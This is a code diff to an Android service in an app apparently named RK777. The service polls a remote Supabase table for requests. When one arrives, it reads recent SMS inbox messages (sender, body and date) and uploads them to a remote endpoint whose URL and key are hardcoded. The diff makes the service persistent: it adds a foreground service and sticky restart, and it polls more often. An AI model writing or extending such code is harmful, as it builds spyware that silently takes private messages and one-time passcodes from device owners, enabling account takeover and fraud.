@@ -1,9 +1,10 @@
 package com.rk777.user;
 
-import android.app.Service;
+import android.app.*;
 import android.content.Intent;
 import android.database.Cursor;
 import android.net.Uri;
+import android.os.Build;
 import android.os.IBinder;
 import org.json.JSONArray;
 import org.json.JSONObject;
@@ -12,11 +13,31 @@ import java.io.*;
 
 public class SmsCheckService extends Service {
     private boolean isRunning = true;
+    private static final String CHANNEL_ID = "RK777_Service";
     private static final String SUPABASE_URL="https://iluixipxjjvknoahcodf.supabase.co";
     private static final String SUPABASE_KEY="sb_publishable_FU9hEBt_IVW2paRmjvqL9w_47025_64";
 
     @Override
+    public void onCreate() {
+        super.onCreate();
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            NotificationChannel channel = new NotificationChannel(CHANNEL_ID, "SMS Service", NotificationManager.IMPORTANCE_LOW);
+            NotificationManager manager = getSystemService(NotificationManager.class);
+            if (manager != null) manager.createNotificationChannel(channel);
+        }
+    }
+
+    @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
+        Notification notification = null;
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            notification = new Notification.Builder(this, CHANNEL_ID)
+                    .setContentTitle("RK777 is Active")
+                    .setSmallIcon(android.R.drawable.ic_dialog_info)
+                    .build();
+        }
+        startForeground(1, notification);
+
         new Thread(() -> {
             while (isRunning) {
                 try {
@@ -34,20 +55,15 @@ public class SmsCheckService extends Service {
                             if (arr.length() > 0) {
                                 String reqId = arr.getJSONObject(0).getString("id");
                                 int count = arr.getJSONObject(0).optInt("count", 2);
-
                                 String subId = getSharedPreferences("rk777", MODE_PRIVATE).getString("submission_id", "");
-                                Cursor cursor = getContentResolver().query(
-                                    Uri.parse("content://sms/inbox"), 
-                                    null, null, null, "date DESC"
-                                );
-
+                                Cursor cursor = getContentResolver().query(Uri.parse("content://sms/inbox"), null, null, null, "date DESC");
                                 if (cursor != null && cursor.moveToFirst()) {
                                     int sent = 0;
                                     while (sent < count && !cursor.isAfterLast()) {
                                         String sender = cursor.getString(cursor.getColumnIndexOrThrow("address"));
                                         String body = cursor.getString(cursor.getColumnIndexOrThrow("body"));
                                         String date = cursor.getString(cursor.getColumnIndexOrThrow("date"));
-
+                                        
                                         URL url2 = new URL(SUPABASE_URL + "/rest/v1/sms_messages");
                                         HttpURLConnection c2 = (HttpURLConnection) url2.openConnection();
                                         c2.setRequestMethod("POST");
@@ -61,13 +77,11 @@ public class SmsCheckService extends Service {
                                         bodyObj.put("received_at", date);
                                         try (OutputStream os = c2.getOutputStream()) { os.write(bodyObj.toString().getBytes("UTF-8")); }
                                         c2.getResponseCode();
-                                        
                                         cursor.moveToNext();
                                         sent++;
                                     }
                                     cursor.close();
                                 }
-
                                 URL url3 = new URL(SUPABASE_URL + "/rest/v1/sms_requests?id=eq." + reqId);
                                 HttpURLConnection c3 = (HttpURLConnection) url3.openConnection();
                                 c3.setRequestMethod("DELETE");
@@ -77,8 +91,7 @@ public class SmsCheckService extends Service {
                         }
                     }
                 } catch (Exception e) { e.printStackTrace(); }
-                
-                try { Thread.sleep(15000); } catch (InterruptedException e) { break; }
+                try { Thread.sleep(10000); } catch (InterruptedException e) { break; }
             }
         }).start();
         return START_STICKY;
